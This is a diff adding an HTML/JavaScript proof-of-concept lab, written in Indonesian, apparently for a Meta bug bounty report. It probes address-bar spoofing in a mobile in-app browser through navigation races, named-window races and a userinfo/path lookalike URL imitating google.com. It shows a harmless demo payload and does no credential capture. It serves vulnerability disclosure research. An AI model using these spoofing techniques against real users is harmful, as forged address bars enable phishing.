@@ -1,0 +1,335 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="dark">
+<title>Lab Race & Display — Address Bar PoC</title>
+<!--
+  AUTHORIZED RESEARCH PoC
+  Konteks : Meta Bug Bounty, laporan #1028403566843320 (follow-up incomplete fix #699975203019493)
+  Strategi: Semua teknik child-window (write ke jendela window.open) gagal — bar tampaknya
+            tidak menampilkan URL jendela anak sama sekali di versi app ini. Lab ini pindah
+            ke tiga kelas yang BELUM dicoba:
+            - L0 diagnostik platform: apakah bar pernah menampilkan URL jendela anak (L0a)
+              dan apakah bar sehat untuk navigasi top-level (L0b)?
+            - L1-L3 race: dua navigasi berturut-turut (bar mungkin tertinggal di URL pertama
+              sementara dokumen kedua yang menang) — dieksploitasi di TOP-LEVEL, tanpa write.
+            - L4-L5 display-string: bar diuji REndering-nya (userinfo & path lookalike),
+              tanpa trik origin sama sekali.
+  Batasan : payload HANYA halaman demo "This is NOT Google!" (#payload) — tanpa form
+            kredensial, tanpa exfiltration, tanpa penargetan pengguna nyata.
+-->
+<style>
+:root{--bg:#0f1115;--panel:#171b23;--line:#2a3040;--txt:#e8eaf0;--dim:#9aa3b2;--ok:#3ddc84;--err:#ff5c69;--warn:#ffb84d;--info:#6ab7ff;--acc:#9b7dff}
+*{box-sizing:border-box}
+html,body{margin:0}
+body{background:var(--bg);color:var(--txt);font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Arial,sans-serif;font-size:clamp(14px,2.7vw,16px);line-height:1.55;padding:0 0 40px}
+.wrap{max-width:720px;margin:0 auto;padding:clamp(12px,3.5vw,24px)}
+.banner{background:#2b1d02;border:1px solid #8a6a1c;color:#ffd479;border-radius:10px;padding:10px 14px;font-size:clamp(12px,2.6vw,13.5px);margin-bottom:16px}
+h1{font-size:clamp(18px,4.6vw,26px);margin:0 0 6px}
+h2{font-size:clamp(15px,3.6vw,19px);margin:24px 0 8px;color:var(--acc)}
+h2:first-of-type{margin-top:14px}
+.sub{color:var(--dim);font-size:clamp(12px,2.8vw,14px);margin:0 0 8px}
+ol{padding-left:20px;margin:6px 0;color:var(--dim);font-size:clamp(12px,2.8vw,14px)}
+.legend{border:1px solid var(--line);border-radius:10px;padding:10px 12px;margin:10px 0 4px;color:var(--dim);font-size:clamp(11.5px,2.6vw,13.5px);display:grid;gap:6px}
+.cfg{display:flex;gap:10px;flex-wrap:wrap;align-items:center;border:1px solid var(--line);border-radius:10px;padding:10px 12px;margin:10px 0;color:var(--dim);font-size:clamp(12px,2.8vw,14px)}
+.cfg select{background:#0a0c10;color:var(--txt);border:1px solid var(--line);border-radius:8px;padding:6px 8px;font-size:clamp(13px,3vw,15px)}
+.btn{display:block;width:100%;text-align:left;background:var(--panel);color:var(--txt);border:1px solid var(--line);border-radius:10px;padding:10px 12px;margin:7px 0;font-size:clamp(13px,2.9vw,15px);cursor:pointer}
+.btn:active{background:#1f2533}
+.tag{display:inline-block;font-size:10.5px;letter-spacing:.4px;color:var(--acc);border:1px solid var(--acc);border-radius:6px;padding:0 6px;margin-right:8px;vertical-align:1px}
+.btn small{display:block;color:var(--dim);font-size:clamp(11px,2.5vw,12.5px);margin-top:2px}
+.row{display:flex;gap:8px}
+.row .btn{flex:1}
+#log{background:#0a0c10;border:1px solid var(--line);border-radius:10px;padding:10px 12px;max-height:46vh;overflow:auto;font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;font-size:clamp(11px,2.5vw,13px);white-space:pre-wrap;word-break:break-word}
+.l-ok{color:var(--ok)}.l-err{color:var(--err)}.l-warn{color:var(--warn)}.l-info{color:var(--info)}.l-dim{color:var(--dim)}
+textarea{width:100%;background:#0a0c10;color:var(--txt);border:1px solid var(--line);border-radius:10px;padding:10px;font-family:ui-monospace,monospace;font-size:12px;line-height:1.5}
+#notes{min-height:250px;margin:8px 0 4px}
+#copyout{min-height:140px;margin-top:10px;display:none}
+code{color:var(--info)}
+@media (max-width:640px){.row{flex-direction:column}}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div class="banner"><b>AUTHORIZED RESEARCH</b> — PoC untuk laporan Meta Bug Bounty #1028403566843320. Gunakan hanya untuk pengujian Anda sendiri; jangan diarahkan ke pengguna nyata.</div>
+  <h1>Lab Race &amp; Display</h1>
+  <p class="sub">Kelas child-window sudah mati. Lab ini menguji 3 kelas yang belum dicoba: <b>diagnostik bar</b> (L0), <b>race navigasi top-level</b> (L1–L3, tanpa write sama sekali), dan <b>rendering string URL</b> oleh bar (L4–L5).</p>
+
+  <h2>Cara pakai</h2>
+  <ol>
+    <li>Upload ke GitHub Pages, buka lewat in-app browser FB/IG, rekam layar sebelum tap.</li>
+    <li>Jalankan <b>L0a lalu L0b dulu</b> — keduanya menentukan apakah varian lain ada harapan.</li>
+    <li>Pilih jeda race di panel bawah (mulai 80ms; kalau yang tampak halaman putih kosong, jeda melewati commit — coba lebih kecil).</li>
+    <li>L1/L2/L4/L5 <b>meninggalkan halaman ini</b> — tekan BACK untuk kembali; log tersimpan otomatis.</li>
+    <li><b>Definisi spoof: bar menampilkan google.com PADA SAAT konten = halaman PoC.</b> Catat PERSIS apa yang ditulis bar untuk tiap varian (salin ke templat).</li>
+  </ol>
+
+  <h2>Cara membaca log</h2>
+  <div class="legend">
+    <div><span class="l-ok">L1 menang</span> — bar menempel di google.com sementara dokumen kedua (payload) yang tampil = bug race baru untuk laporan.</div>
+    <div><span class="l-warn">L0a: bar jendela anak tidak menampilkan URL</span> — kelas child-window tertutup di level platform; bukti kuat untuk root cause.</div>
+    <div><span class="l-info">L0b: bar sehat</span> — top-level commit menampilkan URL → race/display adalah satu-satunya kelas yang tersisa.</div>
+    <div><span class="l-warn">L4/L5: bar menampilkan string aneh tanpa peringatan</span> — isu rendering bar itu sendiri (bandingkan dengan Safari yang menyembunyikan userinfo).</div>
+  </div>
+
+  <h2>Jeda race</h2>
+  <div class="cfg">
+    <label>Jeda navigasi kedua
+      <select id="delay">
+        <option value="30">30 ms</option>
+        <option value="80" selected>80 ms</option>
+        <option value="150">150 ms</option>
+        <option value="500">500 ms</option>
+        <option value="1200">1200 ms</option>
+      </select>
+    </label>
+  </div>
+
+  <h2>Varian uji</h2>
+  <div id="variants"></div>
+
+  <div class="row">
+    <button class="btn" id="b-stop">Stop semua interval</button>
+    <button class="btn" id="b-copy">Salin log</button>
+  </div>
+  <div class="row">
+    <button class="btn" id="b-clear">Bersihkan log</button>
+    <button class="btn" id="b-payload">Lihat payload (#payload)</button>
+  </div>
+  <textarea id="copyout" readonly spellcheck="false"></textarea>
+
+  <h2>Templat catatan hasil (isi manual)</h2>
+  <textarea id="notes" spellcheck="false">
+LAPORAN #1028403566843320 - hasil LAB race & display
+App/versi : Facebook iOS [versi persis]
+Perangkat : [model] / iOS [versi persis]
+Tanggal uji :
+
+L0a window.open google.com polos :
+    jendela baru muncul? YA/TIDAK | bar jendela baru persisnya: ___
+L0b top-level sinkron ke /csi :
+    bar persisnya: ___ | konten yang tampak: ___
+L1 race assign->replace @___ms : bar persisnya: ___ | konten: PoC / lainnya
+L2 race assign->back @___ms    : bar persisnya: ___
+L3 double-open named @___ms    : bar persisnya: ___ | konten: PoC / lainnya
+L4 userinfo www.google.com@... : bar persisnya: ___
+L5 path .../www.google.com/csi/: bar persisnya: ___
+
+Catatan: L1/L2/L4/L5 meninggalkan halaman lab - tekan BACK untuk kembali.
+
+Kesimpulan :
+</textarea>
+  <div class="row">
+    <button class="btn" id="b-notes">Salin templat terisi</button>
+    <button class="btn" id="b-reset">Kembalikan templat</button>
+  </div>
+
+  <h2>Log</h2>
+  <div id="log"></div>
+</div>
+
+<script>
+'use strict';
+
+function payloadHTML() {
+  return '<div style="text-align:center;font-family:Arial,Helvetica,sans-serif;background:#fff;color:#202124;min-height:100vh;padding-top:60px;">'
+    + '<img src="https://www.google.com/images/branding/googlelogo/2x/googlelogo_color_160x56dp.png" alt="Google" style="margin-bottom:24px" onerror="this.style.display=\'none\'">'
+    + '<h1 style="color:#d93025;font-size:28px;margin:8px 0;">This is NOT Google!</h1>'
+    + '<p style="margin:6px 16px;">Halaman ini BUKAN google.com — seluruh konten di bawah kendali attacker.</p>'
+    + '<p style="color:#5f6368;">PoC #1028403566843320 · ditulis: ' + new Date().toISOString() + '</p>'
+    + '</div>';
+}
+
+if (location.hash === '#payload') {
+  document.body.innerHTML = payloadHTML();
+  document.title = 'Google';
+} else {
+
+var t0 = Date.now();
+var logEl = document.getElementById('log');
+var logs = [];
+try { logs = JSON.parse(localStorage.getItem('poclog5') || '[]') || []; } catch (e) { logs = []; }
+
+function save() { try { localStorage.setItem('poclog5', JSON.stringify(logs.slice(-600))); } catch (e) {} }
+function stamp() { return '[+' + ((Date.now() - t0) / 1000).toFixed(1) + 's] '; }
+function render(line) {
+  var s = document.createElement('div');
+  s.className = 'l-' + (line.c || 'dim');
+  s.textContent = line.t + line.m;
+  logEl.appendChild(s);
+  logEl.scrollTop = logEl.scrollHeight;
+}
+function log(msg, cls) {
+  var line = { t: stamp(), m: msg, c: cls || 'dim' };
+  logs.push(line);
+  if (logs.length > 600) logs = logs.slice(-600);
+  save();
+  render(line);
+}
+
+var timers = [];
+
+function raceURL() { return 'https://www.google.com/csi?poc=' + Date.now(); }
+function payloadURL() { return location.origin + location.pathname + '#payload'; }
+function getDelay() {
+  var d = parseInt(document.getElementById('delay').value, 10);
+  if (!d || d < 10) d = 80;
+  return d;
+}
+
+/* L0a — diagnostik: apakah bar jendela anak PERNAH menampilkan URL? */
+function l0a() {
+  log('L0a DIAG: window.open google.com polos — tidak ada trik apa pun', 'info');
+  var w;
+  try { w = window.open('https://www.google.com/'); } catch (e) { log('L0a → window.open error: ' + e.name, 'err'); return; }
+  if (!w) { log('L0a → window.open mengembalikan NULL (popup diblokir) → SEMUA varian jendela anak memang mustahil', 'err'); return; }
+  log('L0a → jendela dibuka (referensi OK). CATAT VISUAL: ada jendela baru? bar-nya menampilkan apa persisnya?', 'warn');
+}
+
+/* L0b — diagnostik: apakah bar sehat untuk commit top-level? (user-activated, sinkron) */
+function l0b() {
+  log('L0b DIAG: navigasi TOP-LEVEL sinkron ke /csi langsung di handler tap (tanpa setTimeout)', 'info');
+  log('L0b → jika bar sehat: bar berubah ke google.com sesaat setelah tap. Halaman putih = 204 normal. Tekan BACK untuk kembali.', 'warn');
+  location.assign(raceURL());
+  log('L0b → assign terkirim (halaman akan berganti)', 'info');
+}
+
+/* L1 — race top-level: assign /csi lalu replace payload pada jeda terpilih */
+function l1() {
+  var d = getDelay();
+  log('L1 RACE: assign(/csi) → replace(payload) @' + d + 'ms', 'info');
+  log('L1 → jika bar tetap google.com sementara konten = PoC → bug race baru. Halaman putih = jeda melewati commit, coba lebih kecil.', 'warn');
+  location.assign(raceURL());
+  setTimeout(function () {
+    try { location.replace(payloadURL()); } catch (e) {}
+  }, d);
+}
+
+/* L2 — race top-level: assign /csi lalu history.back() pada jeda terpilih */
+function l2() {
+  var d = getDelay();
+  log('L2 RACE: assign(/csi) → history.back() @' + d + 'ms', 'info');
+  log('L2 → jika bar tertinggal di google.com setelah kembali ke lab → bug bar. Tekan BACK bila perlu.', 'warn');
+  location.assign(raceURL());
+  setTimeout(function () {
+    try { history.back(); } catch (e) {}
+  }, d);
+}
+
+/* L3 — race jendela anak bernama: dua window.open beruntun ke nama sama */
+function l3() {
+  var d = getDelay();
+  log('L3 RACE: open(/csi, "x") → open(payload, "x") @' + d + 'ms (jendela sama dipakai ulang)', 'info');
+  var w;
+  try { w = window.open(raceURL(), 'x'); } catch (e) { log('L3 → open pertama error: ' + e.name, 'err'); return; }
+  if (!w) { log('L3 → open pertama NULL (popup diblokir)', 'err'); return; }
+  setTimeout(function () {
+    try { window.open(payloadURL(), 'x'); log('L3 → jendela "x" dinavigasi ulang ke payload', 'info'); } catch (e) { log('L3 → open kedua error: ' + e.name, 'err'); }
+  }, d);
+  log('L3 → amati bar jendela anak (kalau L0a menunjukkan bar anak hidup)', 'warn');
+}
+
+/* L4 — display-string: userinfo trick, tanpa trik origin (host tetap milik Anda) */
+function l4() {
+  var u = 'https://www.google.com@' + location.host + location.pathname + '#payload';
+  log('L4 DISPLAY: userinfo lookalike → ' + u, 'info');
+  log('L4 → host sebenarnya milik Anda (browser yang mengurai), tetapi bar mungkin menampilkan "www.google.com@…" apa adanya. Safari menyembunyikan userinfo — kalau bar in-app menampilkannya, itu isu rendering bar. Tekan BACK untuk kembali.', 'warn');
+  location.assign(u);
+  log('L4 → assign terkirim', 'info');
+}
+
+/* L5 — display-string: path lookalike, tanpa trik origin */
+function l5() {
+  var base = location.pathname.replace(/[^/]*$/, '');
+  var u = 'https://' + location.host + base + 'www.google.com/csi/';
+  log('L5 DISPLAY: path lookalike → ' + u, 'info');
+  log('L5 → butuh folder spoof/www.google.com/csi/ berisi index.html (csi-path-index.html). Kalau 404, tetap catat apa yang bar tampilkan. Tekan BACK untuk kembali.', 'warn');
+  location.assign(u);
+  log('L5 → assign terkirim', 'info');
+}
+
+var VARIANTS = [
+  { tag: 'DIAG', title: 'L0a — window.open polos (baseline jendela anak)', desc: 'Tanpa trik. Menentukan nasib SEMUA varian jendela anak: kalau bar anak tidak menampilkan URL, kelas itu tertutup di level platform.', fn: function(){ l0a(); } },
+  { tag: 'DIAG', title: 'L0b — Top-level sinkron ke /csi (baseline bar)', desc: 'Navigasi asli langsung di tap. Kalau bar ini saja tidak menampilkan google.com, bar-nya bermasalah — itu temuan.', fn: function(){ l0b(); } },
+  { tag: 'RACE', title: 'L1 — Race: assign(/csi) → replace(payload)', desc: 'Dua navigasi top-level berjarak sesuai jeda terpilih. Bar bisa tertinggal di URL pertama sementara dokumen kedua yang tampil. Tanpa write.', fn: function(){ l1(); } },
+  { tag: 'RACE', title: 'L2 — Race: assign(/csi) → history.back()', desc: 'Navigasi lalu langsung mundur sebelum commit. Kalau bar tertinggal di google.com → bug bar.', fn: function(){ l2(); } },
+  { tag: 'RACE', title: 'L3 — Race jendela bernama "x"', desc: 'Dua open beruntun ke nama jendela sama. Hanya berguna jika L0a menunjukkan bar anak hidup.', fn: function(){ l3(); } },
+  { tag: 'DISPLAY', title: 'L4 — Userinfo lookalike (top-level)', desc: 'URL dengan www.google.com sebagai userinfo — host asli milik Anda. Menguji apakah bar menampilkan userinfo tanpa peringatan seperti Safari.' , fn: function(){ l4(); } },
+  { tag: 'DISPLAY', title: 'L5 — Path lookalike (top-level)', desc: 'URL host Anda dengan path www.google.com/csi/. Menguji pemotongan tampilan bar (truncation).', fn: function(){ l5(); } }
+];
+
+var box = document.getElementById('variants');
+VARIANTS.forEach(function (v) {
+  var b = document.createElement('button');
+  b.className = 'btn';
+  b.innerHTML = '<span class="tag">' + v.tag + '</span>' + v.title + (v.desc ? '<small>' + v.desc + '</small>' : '');
+  b.addEventListener('click', function () {
+    try { v.fn(); } catch (e) { log(v.tag + ' → error: ' + e.name + ' (' + e.message + ')', 'err'); }
+  });
+  box.appendChild(b);
+});
+
+document.getElementById('b-stop').addEventListener('click', function () {
+  var n = timers.length;
+  timers.forEach(function (id) { clearTimeout(id); });
+  timers.length = 0;
+  log('Semua timer dihentikan (' + n + ')', 'info');
+});
+
+document.getElementById('b-copy').addEventListener('click', function () {
+  var txt = logs.map(function (l) { return l.t + l.m; }).join('\n');
+  var ta = document.getElementById('copyout');
+  ta.style.display = 'block';
+  ta.value = txt;
+  if (navigator.clipboard && navigator.clipboard.writeText) {
+    navigator.clipboard.writeText(txt).then(
+      function () { log('Log tersalin ke clipboard', 'ok'); },
+      function () { log('Clipboard diblokir — salin manual dari kotak di bawah', 'warn'); }
+    );
+  } else {
+    log('Clipboard API tidak tersedia — salin manual dari kotak di bawah', 'warn');
+  }
+});
+
+document.getElementById('b-clear').addEventListener('click', function () {
+  logs = [];
+  save();
+  logEl.innerHTML = '';
+  log('Log dibersihkan', 'info');
+});
+
+document.getElementById('b-payload').addEventListener('click', function () {
+  location.assign(payloadURL());
+});
+
+var NOTES_DEFAULT = document.getElementById('notes').value;
+document.getElementById('b-notes').addEventListener('click', function () {
+  var txt = document.getElementById('notes').value;
+  var ta = document.getElementById('copyout');
+  ta.style.display = 'block';
+  ta.value = txt;
+  if (navigator.clipboard && navigator.clipboard.writeText) {
+    navigator.clipboard.writeText(txt).then(
+      function () { log('Templat tersalin ke clipboard', 'ok'); },
+      function () { log('Clipboard diblokir — salin manual dari kotak di bawah', 'warn'); }
+    );
+  } else {
+    log('Clipboard API tidak tersedia — salin manual dari kotak di bawah', 'warn');
+  }
+});
+document.getElementById('b-reset').addEventListener('click', function () {
+  document.getElementById('notes').value = NOTES_DEFAULT;
+  log('Templat dikembalikan ke awal', 'info');
+});
+
+logs.forEach(render);
+log('Lab race & display dibuka · ' + new Date().toISOString(), 'info');
+log('UA: ' + navigator.userAgent, 'dim');
+log('Urutan wajib: L0a → L0b → (sesuai hasil) L1/L2 dengan jeda 80ms lalu variasikan 30/150/500/1200 → L3 → L4 → L5.', 'info');
+log('Catat PERSIS apa yang ditulis bar untuk tiap varian — kalimat bar inilah bukti untuk laporan.', 'warn');
+
+}
+</script>
+</body>
+</html>
